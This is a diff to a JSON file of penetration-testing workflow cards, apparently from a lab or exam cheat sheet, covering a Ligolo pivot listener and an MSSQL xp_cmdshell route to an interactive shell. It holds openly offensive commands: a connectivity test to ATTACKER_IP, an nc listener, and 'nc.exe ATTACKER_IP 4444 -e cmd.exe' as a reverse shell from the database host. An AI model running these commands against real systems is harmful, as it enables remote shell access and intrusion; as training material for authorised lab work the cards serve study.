@@ -5971,15 +5971,23 @@
    },
    {
     "cmd": "listener_add --addr 0.0.0.0:4444 --to 127.0.0.1:4444 --tcp",
-    "explanation": "At the Ligolo [Agent ...] prompt, select the pivot on the target network and add this listener. Set Callback IP on this card to that pivot host’s internal IP. Run this at the Ligolo prompt, not at SQL>.",
+    "explanation": "At the Ligolo [Agent ...] prompt, select the pivot on the target network and add this listener. Set Callback IP on this card to that pivot host’s internal IP. If bind says the port is in use, inspect existing listeners on the pivot before starting another on that port.",
     "workflow": true,
     "section": "OPTIONAL · INTERACTIVE SHELL",
     "route": "1 · Sysadmin",
     "client": "ligolo"
    },
    {
+    "cmd": "xp_cmdshell powershell -NoProfile -Command \"Test-NetConnection ATTACKER_IP -Port 4444 -InformationLevel Quiet\"",
+    "explanation": "At SQL>: test TCP from MS02 to the pivot Callback IP while the Ligolo listener is running. True means this port accepts a connection. False means check the Callback IP, pivot listener bind, tunnel state, and Windows firewall. The test can consume a one-shot Kali listener, so start it again before the shell step.",
+    "section": "OPTIONAL · INTERACTIVE SHELL",
+    "route": "1 · Sysadmin",
+    "workflow": true,
+    "callback": true
+   },
+   {
     "cmd": "rlwrap nc -lvnp 4444",
-    "explanation": "On Kali, in a second terminal: start the listener after any TCP reachability test. Leave it open while you run the SQL callback command.",
+    "explanation": "On Kali, in a second terminal: start the listener after the TCP test. Leave it open while you run the SQL callback command. If it is not listening on Kali, the pivot has nowhere to forward the connection.",
     "section": "OPTIONAL · INTERACTIVE SHELL",
     "route": "1 · Sysadmin",
     "workflow": true,
@@ -5992,6 +6000,13 @@
     "route": "1 · Sysadmin",
     "workflow": true,
     "client": "mssqlclient"
+   },
+   {
+    "cmd": "xp_cmdshell cmd /c \"if exist C:\\Users\\Public\\nc.exe (echo NC_PRESENT) else (echo NC_MISSING)\"",
+    "explanation": "At SQL>: confirm nc.exe exists on MS02 before trying the callback. If NC_MISSING appears, repeat the upload and inspect the upload output. If NC_PRESENT appears but the callback still fails, check the TCP result and the Kali listener.",
+    "section": "OPTIONAL · INTERACTIVE SHELL",
+    "route": "1 · Sysadmin",
+    "workflow": true
    },
    {
     "cmd": "xp_cmdshell C:\\Users\\Public\\nc.exe ATTACKER_IP 4444 -e cmd.exe",
